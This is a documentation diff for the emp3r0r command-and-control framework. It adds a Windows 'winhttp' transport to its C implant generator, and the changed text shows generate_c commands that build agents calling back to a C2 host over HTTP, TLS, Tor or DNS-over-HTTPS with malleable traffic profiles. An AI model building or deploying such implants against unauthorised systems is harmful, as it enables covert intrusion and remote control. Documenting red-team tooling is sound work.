@@ -305,9 +305,10 @@ than a Go payload type, and `--arch` selects a C toolchain target:
 generate_c --type linux_glibc --arch amd64 --cc your.domain.com
 generate_c --cc your.domain.com --crypto mbedtls --gzip none
 # transports: http_raw (default, self-contained plain HTTP), libcurl,
-# libssl (raw TCP + TLS), tor (custom SOCKS5 transport)
+# libssl (raw TCP + TLS), tor (custom SOCKS5 transport), winhttp (Windows native HTTP/TLS)
 generate_c --cc your.domain.com --transport libcurl
 generate_c --cc your.domain.com --transport libssl
+generate_c --type windows_gnu --cc https://your.domain.com --transport winhttp
 generate_c --cc abcdefghijklmnop.onion:80 --type linux_glibc --transport tor --transport-option socks5=127.0.0.1:9050
 # resolve the C2 host over DNS-over-HTTPS
 generate_c --cc your.domain.com --doh https://1.1.1.1/dns-query
@@ -338,13 +339,16 @@ Available `--type`: `linux_glibc`, `linux_musl`, `windows_gnu`. Available
 `386`, `arm64` on Windows. `riscv64` requires `--type linux_musl`;
 `--format shellcode` requires `amd64` and `linux_glibc`. Available
 `--transport`: `http_raw` (default, plain HTTP, no external libraries),
-`libcurl` (HTTP/HTTPS), `libssl` (plain HTTP plus HTTPS via libssl), `tor`
-(custom SOCKS5 transport), or a custom `transport_<name>.c`. `--doh` resolves the C2
-host over DNS-over-HTTPS (libcurl transport uses its native DoH;
-`http_raw`/`libssl` use a runtime-loaded libcurl DoH client). The malleable HTTP
-profile is configured in `emp3r0r.json` under `malleable_c2`; an incomplete
-profile is replaced with a complete random one when an agent is generated. The
-same profile applies to every HTTP transport.
+`winhttp` (Windows native HTTP/TLS; the only TLS transport for a Windows C
+agent), `libcurl` (Linux HTTP/HTTPS), `libssl` (Linux plain HTTP plus HTTPS),
+`tor` (Linux custom SOCKS5 transport), or a custom `transport_<name>.c`. A
+Windows C agent accepts only `http_raw` and `winhttp`; its crypto is always
+vendored mbedTLS. `--doh` resolves the C2 host over DNS-over-HTTPS (libcurl
+uses native DoH; `http_raw`/`libssl` use a runtime-loaded libcurl DoH client;
+`winhttp` uses the Windows resolver). The malleable HTTP profile is configured
+in `emp3r0r.json` under `malleable_c2`; an incomplete profile is replaced with a
+complete random one when an agent is generated. The same profile applies to
+every HTTP transport.
 
 Output: `c_agent_linux_<arch>_<format>_<libc>_<transport>_<crypto>_<gzip>_<dynload>_..._<host>_<port>_<id>`.
 The extension is `.so` for `--format so` and `.bin` for `--format shellcode`.
